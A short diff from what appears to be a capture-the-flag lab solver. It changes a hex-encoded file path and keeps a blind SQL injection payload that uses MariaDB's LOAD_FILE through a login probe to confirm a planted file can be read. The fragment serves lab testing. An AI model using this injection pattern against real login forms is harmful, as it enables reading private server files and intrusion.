@@ -118,7 +118,7 @@ def main():
     )
     assert database_flag == DATABASE_FLAG
     print("PASS: database Flag recovered")
-    file_path_sql = "0x2f6574632f6e67696e782f687474702e642f706179726f6c6c2d61756469742e747874"
+    file_path_sql = "0x2f6574632f6e67696e782f61756469742f706179726f6c6c2d61756469742e747874"
     file_probe = "' OR IF(LENGTH(LOAD_FILE(" + file_path_sql + "))>0,1,0)=1 -- -"
     assert login_probe(file_probe) == "1", "MariaDB cannot read the baked File Disclosure Flag"
     file_flag = extract_blind(
